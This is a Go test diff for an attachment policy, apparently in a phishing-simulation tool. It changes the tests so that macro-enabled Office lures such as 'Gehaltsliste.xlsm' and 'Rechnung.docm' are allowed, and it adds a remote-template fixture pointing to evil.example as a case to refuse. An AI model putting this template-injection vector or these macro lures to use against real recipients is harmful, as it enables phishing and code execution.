@@ -20,10 +20,17 @@ func (s *ModelsSuite) TestAttachmentPolicy(ch *check.C) {
 		{"logo.png", b64("\x89PNG\r\n\x1a\nrest"), ""},
 		{"liste.csv", b64("name;abteilung\nAnna;IT\n"), ""},
 		{"termin.ics", b64("BEGIN:VCALENDAR\nEND:VCALENDAR\n"), ""},
+		// Macro formats are allowed and may carry a macro project.
+		{"Gehaltsliste.xlsm", officeFile(ch, map[string]string{"xl/vbaProject.bin": "\x00"}), ""},
+		{"Rechnung.docm", officeFile(ch, map[string]string{"word/vbaProject.bin": "\x00"}), ""},
+		{"Vorlage.dotm", officeFile(ch, map[string]string{"word/vbaProject.bin": "\x00"}), ""},
+		{"macroenabled.xlsm", officeFile(ch, map[string]string{"[Content_Types].xml": `<Default ContentType="application/vnd.ms-excel.sheet.macroEnabled.main+xml"/>`}), ""},
+		// A macro format that still loads a template from elsewhere is refused.
+		{"remote.docm", officeFile(ch, map[string]string{"word/_rels/settings.xml.rels": `<Relationship Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/t.dotm" TargetMode="External"/>`}), "template"},
 		// Refused by name.
-		{"Gehaltsliste.xlsm", officeFile(ch, map[string]string{"x.xml": "<x/>"}), "macros"},
-		{"Rechnung.docm", officeFile(ch, map[string]string{"x.xml": "<x/>"}), "macros"},
-		{"Rechnung.doc", b64("\xd0\xcf\x11\xe0"), "macros"},
+		{"Rechnung.doc", b64("\xd0\xcf\x11\xe0"), "old .doc format"},
+		{"alt.xls", b64("\xd0\xcf\x11\xe0"), "old .xls format"},
+		{"makro.xlsb", b64("\xd0\xcf\x11\xe0"), "old .xlsb format"},
 		{"setup.exe", b64("MZ"), `type ".exe"`},
 		{"script.js", b64("alert(1)"), `type ".js"`},
 		{"login.html", b64("<form>"), `type ".html"`},
@@ -80,4 +87,20 @@ func (s *ModelsSuite) TestAttachmentInspectFindsTracking(ch *check.C) {
 	info = InspectAttachment(Attachment{Name: "a.pdf", Content: b64("%PDF-1.7 https://x/track/attachment")})
 	ch.Assert(info.TrackingPossible, check.Equals, false)
 	ch.Assert(info.Tracking, check.Equals, false)
+
+	// A macro file: the macro reads the per-recipient address from a plain
+	// XML part (here a defined name), which is where tracking is detected
+	// and personalised. The macro project itself is reported.
+	macro := officeFile(ch, map[string]string{
+		"xl/workbook.xml":   `<workbook><definedNames><definedName name="hlTrack">"https://hookline.example.com/track/attachment"</definedName></definedNames></workbook>`,
+		"xl/vbaProject.bin": "\x00macrocode",
+	})
+	info = InspectAttachment(Attachment{Name: "report.xlsm", Content: macro})
+	ch.Assert(info.Allowed, check.Equals, true)
+	ch.Assert(info.TrackingPossible, check.Equals, true)
+	ch.Assert(info.Tracking, check.Equals, true)
+	ch.Assert(info.Macros, check.Equals, true)
+
+	info = InspectAttachment(Attachment{Name: "plain.xlsx", Content: officeFile(ch, map[string]string{"xl/workbook.xml": "<workbook/>"})})
+	ch.Assert(info.Macros, check.Equals, false)
 }
